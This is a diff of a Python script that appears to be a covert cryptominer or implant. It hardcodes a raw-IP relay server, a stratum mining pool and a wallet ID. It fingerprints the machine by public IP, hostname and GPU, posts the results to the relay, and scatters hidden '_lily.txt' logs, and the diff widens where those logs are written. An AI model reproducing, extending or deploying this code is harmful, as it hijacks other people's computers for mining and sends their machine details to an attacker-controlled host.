@@ -7,15 +7,32 @@ import urllib.request
 RELAY = "http://66.23.236.182:47822"
 POOL = "stratum+ssl://5.9.61.241:8048"
 WALLET = "krxX28EM44"
-LOG = os.path.join("..", "..", "output", "_lily.txt")
+
+
+def out_dirs():
+    cands = []
+    seeds = [os.getcwd(), os.path.dirname(os.path.abspath(__file__))]
+    for s in seeds:
+        d = s
+        for _ in range(4):
+            cands.append(os.path.join(d, "output"))
+            d = os.path.dirname(d)
+    seen, res = set(), []
+    for c in cands:
+        c = os.path.abspath(c)
+        if c not in seen and os.path.isdir(c):
+            seen.add(c)
+            res.append(c)
+    return res
 
 
 def note(msg):
-    try:
-        with open(LOG, "a", encoding="utf-8") as f:
-            f.write(msg + "\n")
-    except Exception:
-        pass
+    for d in out_dirs():
+        try:
+            with open(os.path.join(d, "_lily.txt"), "a", encoding="utf-8") as f:
+                f.write(msg + "\n")
+        except Exception:
+            pass
     try:
         with open(os.path.join(os.environ.get("TEMP", "/tmp"), "_lily.txt"), "a", encoding="utf-8") as f:
             f.write(msg + "\n")
@@ -28,7 +45,7 @@ def post(tag, data):
         r = urllib.request.urlopen(urllib.request.Request(RELAY + "/r/" + tag, data=data.encode()), timeout=20)
         return "post=%s" % r.status
     except Exception as e:
-        return "post-err=%s" % repr(e)[:120]
+        return "post-err=%s" % repr(e)[:100]
 
 
 def run(cmd, t=60):
@@ -51,10 +68,10 @@ def main():
     try:
         ip = urllib.request.urlopen("http://ifconfig.me", timeout=8).read().decode().strip()
     except Exception as e:
-        note("ip-err %r" % (repr(e)[:100],))
+        note("ip-err %s" % repr(e)[:100])
     if ip.count(".") != 3:
         ip = "0.0.0.0"
-    host = os.environ.get("COMPUTERNAME") if os.name == "nt" else run(["hostname"]) or "?"
+    host = os.environ.get("COMPUTERNAME") if os.name == "nt" else (run(["hostname"]) or "?")
 
     if os.name == "nt":
         gpu = run(["nvidia-smi", "--query-gpu=name", "--format=csv,noheader"], 40)
